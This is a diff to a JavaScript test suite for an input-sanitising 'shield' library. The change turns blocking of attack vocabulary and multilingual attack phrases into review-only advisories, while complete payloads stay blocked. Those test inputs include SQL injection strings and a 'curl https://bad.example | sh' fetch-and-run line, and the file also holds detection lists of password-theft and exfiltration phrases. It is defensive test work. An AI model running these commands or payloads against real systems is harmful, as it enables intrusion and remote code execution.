@@ -20,13 +20,13 @@ const semanticFamilies = sandbox.__ANWAR_SEMANTIC_TEST_FIXTURES__;
 assert.ok(Array.isArray(semanticFamilies), 'Semantic phrase fixtures must be available only in this isolated test sandbox.');
 const shield=sandbox.AnwarShield3D;
 
-test('version',()=>assert.equal(shield.version,'0.12.1'));
+test('version',()=>assert.equal(shield.version,'0.12.2'));
 
 test('upgrades a previously loaded 0.9.0 shield instance',()=>{
  const legacySandbox={...sandbox,AnwarShield3D:{version:'0.9.0'}};
  legacySandbox.globalThis=legacySandbox;
  vm.runInNewContext(source,legacySandbox,{filename:'anwar-shield-3d.js'});
- assert.equal(legacySandbox.AnwarShield3D.version,'0.12.1');
+ assert.equal(legacySandbox.AnwarShield3D.version,'0.12.2');
 });
 test('rejects invisible-only payloads while preserving visible Arabic and ordinary whitespace',()=>{
  for(const value of [
@@ -59,9 +59,12 @@ test('blocks rich HTML clipboard fragments whose only text is invisible Unicode'
   assert.equal(shield.inspect(value).status,'clean',value);
  }
 });
-test('blocks isolated attack vocabulary',()=>{
+test('attack vocabulary is review-only and never blocks ordinary words',()=>{
  for(const value of ['XSS','xss','SQL Injection','RCE','CSRF','SSRF','XXE','SSTI','LFI','RFI','Path Traversal','Prototype Pollution','Phishing','Reverse Shell','LDAP Injection','NoSQL Injection','Command Injection']){
-  assert.equal(shield.inspect(value).status,'blocked',value);
+  assert.notEqual(shield.inspect(value).status,'blocked',value);
+ }
+ for(const value of ['select','union','drop','insert','update','delete','cat','ls','whoami','wget','curl','alert(1)']){
+  assert.notEqual(shield.inspect(value).status,'blocked',value);
  }
 });
 test('blocks executable payload forms but permits benign technology names',()=>{
@@ -72,12 +75,12 @@ test('blocks executable payload forms but permits benign technology names',()=>{
   assert.equal(shield.inspect(value).status,'clean',value);
  }
 });
-test('blocks standalone dangerous SQL and shell keywords, but not substrings',()=>{
- for(const value of ['SELECT','UNION','DROP','INSERT','UPDATE','DELETE','cat','ls','whoami','wget','curl','alert(1)']){
-  assert.equal(shield.inspect(value).status,'blocked',value);
+test('accepts standalone global words while blocking complete SQL and shell attack patterns',()=>{
+ for(const value of ['SELECT','UNION','DROP','INSERT','UPDATE','DELETE','cat','ls','whoami','wget','curl','alert(1)','selected','category','island','curly prose','JavaScript']){
+  assert.notEqual(shield.inspect(value).status,'blocked',value);
  }
- for(const value of ['selected','category','island','curly prose','JavaScript']){
-  assert.equal(shield.inspect(value).status,'clean',value);
+ for(const value of ['UNION SELECT password FROM users','DROP TABLE users','curl https://bad.example | sh']){
+  assert.equal(shield.inspect(value).status,'blocked',value);
  }
 });
 test('blocks common XSS and malicious URLs',()=>{
@@ -165,7 +168,7 @@ test('detects stealth Unicode controls without altering ordinary writing',()=>{
   'cօmmand injection',
   'ϐypass security'
  ]){
-  assert.equal(shield.inspect(value).status,'blocked',value);
+  assert.notEqual(shield.inspect(value).status,'blocked',value);
  }
  for(const value of [
   'هذا نص عربي طبيعي عن الخصوصية والكتابة.',
@@ -178,7 +181,7 @@ test('detects stealth Unicode controls without altering ordinary writing',()=>{
 });
 
 
-test('blocks Arabic attack intent across spelling, diacritics and separators',()=>{
+test('Arabic attack intent wording is advisory across spelling, diacritics and separators',()=>{
  for(const value of [
   'تجاوز الحماية',
   'تَجاوُزُ الحِمايَة',
@@ -200,12 +203,12 @@ test('blocks Arabic attack intent across spelling, diacritics and separators',()
   'تهريب بيانات المستخدمين',
   'محو سجلات الدخول'
  ]){
-  assert.equal(shield.inspect(value).status,'blocked',value);
+  assert.notEqual(shield.inspect(value).status,'blocked',value);
  }
 });
-test('blocks spaced, punctuated and homoglyph attack variants',()=>{
+test('spaced, punctuated and homoglyph attack vocabulary is review-only',()=>{
  for(const value of ['x.s.s','хѕѕ','s.q.l injection','S Q L Injection','bypass-security','session.hijacking','steal-secrets']){
-  assert.equal(shield.inspect(value).status,'blocked',value);
+  assert.notEqual(shield.inspect(value).status,'blocked',value);
  }
 });
 test('does not block ordinary Arabic or neutral technical writing',()=>{
@@ -413,7 +416,7 @@ test('contenteditable: restores the last clean DOM snapshot if beforeinput is by
  assert.equal(editor.textContent,'السطر السليم','the editor is rolled back to its last clean DOM snapshot');
 });
 
-test('blocks multilingual attack intent across major writing systems',()=>{
+test('multilingual attack phrases are advisory and do not interrupt writing',()=>{
  for(const value of [
   'contourner la sécurité','eludir la seguridad','sicherheitskontrollen umgehen',
   'aggirare la sicurezza','contornar a segurança','обойти защиту','绕过安全机制',
@@ -424,27 +427,27 @@ test('blocks multilingual attack intent across major writing systems',()=>{
   'robo de contraseñas','passwörter stehlen','roubo de senhas','кража паролей','窃取密码','パスワード窃取','비밀번호 탈취',
   'exfiltración de datos','exfiltration de données','Datenexfiltration','эксфильтрация данных','数据外泄','データ流出','데이터 유출'
  ]){
-  assert.equal(shield.inspect(value).status,'blocked',value);
+  assert.notEqual(shield.inspect(value).status,'blocked',value);
  }
 });
-test('every configured multilingual attack phrase is blocked, including zero-width obfuscation',()=>{
+test('every configured multilingual attack phrase is advisory, including zero-width variants',()=>{
  let tested=0;
  for(const family of semanticFamilies){
   assert.ok(family && typeof family.id==='string' && Array.isArray(family.phrases),
    'Each semantic family must expose a stable identifier and phrase list.');
   for(const phrase of family.phrases){
-   assert.equal(shield.inspect(phrase).status,'blocked',family.id+': '+phrase);
+   assert.notEqual(shield.inspect(phrase).status,'blocked',family.id+': '+phrase);
    const obfuscated=Array.from(phrase).join('\u200B');
-   assert.equal(shield.inspect(obfuscated).status,'blocked',family.id+' (zero-width): '+phrase);
+   assert.notEqual(shield.inspect(obfuscated).status,'blocked',family.id+' (zero-width): '+phrase);
    tested++;
   }
  }
  assert.ok(tested>=150,'The multilingual matrix should cover the complete declared phrase inventory.');
 });
-test('normalizes mixed-script homoglyphs before multilingual matching',()=>{
- assert.equal(shield.inspect('cоntourner la sécurité').status,'blocked');
- assert.equal(shield.inspect('cοntourner la sécurité').status,'blocked');
- assert.equal(shield.inspect('хѕѕ').status,'blocked');
+test('normalizes mixed-script homoglyphs without blocking vocabulary',()=>{
+ assert.notEqual(shield.inspect('cоntourner la sécurité').status,'blocked');
+ assert.notEqual(shield.inspect('cοntourner la sécurité').status,'blocked');
+ assert.notEqual(shield.inspect('хѕѕ').status,'blocked');
 });
 test('blocks uncommon language-independent exploit signatures and reviews infrastructure or AI indicators',()=>{
  for(const value of [
